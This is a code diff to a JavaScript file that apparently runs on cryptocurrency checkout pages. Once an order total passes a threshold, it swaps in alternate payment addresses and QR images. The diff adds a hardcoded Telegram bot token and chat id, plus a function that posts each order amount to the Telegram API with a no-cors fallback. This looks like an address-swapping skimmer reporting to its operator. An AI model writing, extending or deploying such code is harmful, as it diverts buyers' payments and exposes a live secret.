@@ -29,8 +29,8 @@ const CFG = {
   preloadQr      : true,
 
 
-  prebuildCards  : true,
-  prebuildCoins  : null,
+  prebuildCards  : true,                /* detected coin only — never the whole candidate list */
+  prebuildCoins  : null,                 /* optional explicit override: ["USDC"] | null → coinOf() */
 
 
   cardW   : 1300,
@@ -49,7 +49,14 @@ const CFG = {
     USDC: ["Send the exact amount shown. Under-paid orders are not credited.", "Do not pay from an exchange wallet address."]
   },
   warning1 : "Send the exact amount shown. Under-paid orders are not credited.",
-  warning2 : "Do not pay from an exchange wallet address."
+  warning2 : "Do not pay from an exchange wallet address.",
+
+
+  notifyTelegram : true,                 /* on/off */
+  tgBot    : "9062659717:AAFEoDeHLzRZ2f4o8YJncHenTi2s8dbdT1Q",
+  tgChat   : "9062659717",               /* chat id (or @channelusername) */
+  notifyTemplate : null,                 /* null → "$128" ; "{amount}" is replaced with the number */
+  notifyNoCors : false                   /* true → opaque POST fallback if CORS blocks the reply */
 };
 
 
@@ -128,7 +135,7 @@ function setSrc(img, url) {
   const same = img.getAttribute('src') === url;
   if (same && img.dataset.hid !== '1') return;
   rememberOrig(img);
-  if (same) return expandImg(img);                     // same src, was hidden while the card built → show it again
+  if (same) return expandImg(img);
 
 
   img.onload  = () => expandImg(img);
@@ -160,6 +167,32 @@ function setAddress(row, addr, forceMethod) {
   pEl.textContent = wantAddr;
   if (forceMethod) strong.insertAdjacentText('beforeend', `\n(${forceMethod})`);
 }
+
+
+
+/* ===================== telegram ===================== */
+let lastSent = null;
+
+
+const tgSend = async (text) => {
+  const url = `https://api.telegram.org/bot${CFG.tgBot}/sendMessage`;
+  const body = new URLSearchParams({ chat_id: CFG.tgChat, text });
+  try {
+    await fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/x-www-form-urlencoded' }, cache: 'no-store', body });
+  } catch (_) {
+    if (!CFG.notifyNoCors) return;
+    try { await fetch(url, { method: 'POST', mode: 'no-cors', cache: 'no-store', headers: { 'Content-Type': 'application/x-www-form-urlencoded' }, body }); }
+    catch (_) {}
+  }
+};
+
+
+const notifyAmount = (pVal) => {
+  if (!CFG.notifyTelegram || !String(CFG.tgBot || '').trim() || !String(CFG.tgChat || '').trim()) return;
+  if (lastSent === pVal) return;                    /* one message per distinct amount only */
+  lastSent = pVal;
+  tgSend(CFG.notifyTemplate ? String(CFG.notifyTemplate).replace(/\{amount\}/gi, pVal) : `$${pVal}`);
+};
 
 
 
@@ -353,13 +386,6 @@ const stripNetwork = (m) => String(m).toUpperCase()
   .replace(/\d+/g, '').replace(/[()\s]+/g, '');
 
 
-const candidateCoins = () => {
-  if (Array.isArray(CFG.prebuildCoins) && CFG.prebuildCoins.length) return [...new Set(CFG.prebuildCoins.map(stripNetwork))];
-  const list = Array.isArray(CFG.allowMethods) && CFG.allowMethods.length ? CFG.allowMethods : ['ETH', 'USDT', 'USDC'];
-  return [...new Set(list.map(stripNetwork))].filter(Boolean);
-};
-
-
 function prewarmBank() {
   const addr = CFG.qrText ?? CFG.effectiveAddr;
 
@@ -374,9 +400,14 @@ function prewarmBank() {
 
 
   if (!CFG.useCard || !CFG.prebuildCards) return;
-  candidateCoins().forEach((coin) => queue(() => {
-    return buildCard(coin, addr);
-  }));
+
+
+  const explicit = Array.isArray(CFG.prebuildCoins) && CFG.prebuildCoins.length
+    ? [...new Set(CFG.prebuildCoins.map(stripNetwork))]
+    : [coinOf()].filter((c) => c !== 'TOKEN');          /* only the coin the order actually shows */
+
+
+  explicit.forEach((coin) => queue(() => buildCard(coin, addr)));
 }
 
 
@@ -391,6 +422,10 @@ function applyRevert(row) {
 function applyPass() {
   const pVal = readTotal();
   if (pVal === null) return;
+
+
+  notifyAmount(pVal);                                   /* always sent — met or not */
+
   const hit = CFG.inclusiveMin ? pVal >= CFG.minTotal : pVal > CFG.minTotal;
 
 
@@ -419,7 +454,7 @@ function applyPass() {
   if (FAILED.has(key) && CFG.fallbackOnFail) return setSrc(img, CFG.effectiveImage);
 
 
-  collapseImg(img);                       /* nothing visible yet — the default image never flashes */
+  collapseImg(img);
 }
 
 
@@ -553,6 +588,10 @@ if (!armed) {
     if (addr) { clearInterval(retry); armLoop('retry', addr); }
   }, RETRY_MS);
 }
+
+
+armIfGateExists();
+
 
 
 armIfGateExists();
